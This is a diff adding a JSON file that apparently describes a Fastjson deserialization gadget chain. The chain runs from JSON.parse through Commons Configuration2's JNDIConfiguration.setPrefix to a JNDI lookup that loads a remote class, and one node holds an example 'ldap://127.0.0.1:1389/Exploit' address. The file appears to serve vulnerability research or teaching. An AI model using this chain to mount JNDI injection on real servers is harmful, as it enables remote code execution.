@@ -1,0 +1,52 @@
+{
+  "entry": "JSON.parse",
+  "sink": "JNDIConfiguration -> JNDI lookup",
+  "nodes": [
+    {
+      "id": "n1",
+      "layer": 0,
+      "type": "entry",
+      "title": "Entry parse",
+      "className": "com.alibaba.fastjson.JSON",
+      "method": "parse",
+      "desc": "The request body is controllable.",
+      "params": [],
+      "code": "JSON.parse(text);",
+      "next": [
+        "n2"
+      ]
+    },
+    {
+      "id": "n2",
+      "layer": 3,
+      "type": "gadget",
+      "title": "JNDIConfiguration.setPrefix",
+      "className": "org.apache.commons.configuration2.JNDIConfiguration",
+      "method": "setPrefix",
+      "desc": "prefix points to an LDAP/RMI address.",
+      "params": [
+        {
+          "name": "prefix",
+          "value": "ldap://...",
+          "desc": "JNDI address"
+        }
+      ],
+      "code": "config.setPrefix(\"ldap://127.0.0.1:1389/Exploit\");",
+      "next": [
+        "n3"
+      ]
+    },
+    {
+      "id": "n3",
+      "layer": 5,
+      "type": "sink",
+      "title": "JNDI Lookup",
+      "className": "javax.naming.InitialContext",
+      "method": "lookup",
+      "desc": "Triggers a lookup to load a remote class.",
+      "params": [],
+      "code": "ctx.lookup(prefix);",
+      "next": []
+    }
+  ]
+}
